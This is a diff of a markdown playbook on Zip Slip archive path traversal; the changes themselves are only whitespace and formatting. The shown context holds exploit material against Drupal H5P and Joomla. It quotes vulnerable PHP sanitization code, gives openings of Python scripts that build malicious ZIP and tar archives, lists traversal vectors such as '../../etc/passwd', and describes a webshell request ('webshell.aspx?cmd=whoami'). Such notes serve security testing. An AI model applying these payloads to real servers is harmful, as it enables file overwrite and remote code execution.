@@ -5,6 +5,7 @@
 Zip Slip = archive files (ZIP, TAR, JAR, WAR, H5P) contain `../` or `..\` filenames. App extracts server-side without verifying output path stays in destination → arbitrary file write → webshell RCE → P1.
 
 Two failure modes:
+
 1. **Windows backslash bypass** — sanitization checks only forward-slash; misses `..\` sequences.
 2. **Path.clean() misconception** — `Path::clean()` normalizes separators only, doesn't validate destination.
 
@@ -27,6 +28,7 @@ curl -s "https://target.com/administrator/manifests/files/joomla.xml" | grep -i 
 ## Variant 1: Windows Backslash Bypass (ZIP with `..\` sequences)
 
 **Vulnerable regex (PHP):**
+
 ```php
 $fileName = $zip->statIndex($i)['name'];
 // Checks forward-slash followed by dot/underscore only
@@ -41,6 +43,7 @@ if (preg_match('/(^[\._]|\/[\._])/', $fileName) !== 0) {
 Present in Drupal H5P module ≤2.0.0-alpha2 (fixed 7.x-1.51 / 2.0.0-alpha3, KIS-2022-06).
 
 **Craft malicious ZIP:**
+
 ```python
 import zipfile
 
@@ -52,7 +55,7 @@ with zipfile.ZipFile('evil.zip', 'w') as zf:
 **Steps:** Upload → request `https://target.com/webshell.aspx?cmd=whoami`.
 
 | Platform | Separator | Vector |
-|-----------|---------------|---------|
+| ----------- | --------------- | --------- |
 | Linux/Mac | `/` | `../../etc/passwd` |
 | Windows | `\` and `/` | `..\..\web\evil.aspx` |
 | Both | Mixed | `../` + `..\` both valid |
@@ -66,6 +69,7 @@ with zipfile.ZipFile('evil.zip', 'w') as zf:
 **Fixed:** Joomla 3.10.7, 4.1.1
 
 **Vulnerable code (`Tar.php`):**
+
 ```php
 $path = Path::clean($destination . '/' . $this->metadata[$i]['name']);
 // Path::clean() normalizes separators only — does NOT prevent traversal
@@ -78,6 +82,7 @@ if (!File::write($path, $buffer)) {
 ```
 
 **Craft malicious tar:**
+
 ```python
 import tarfile
 import io
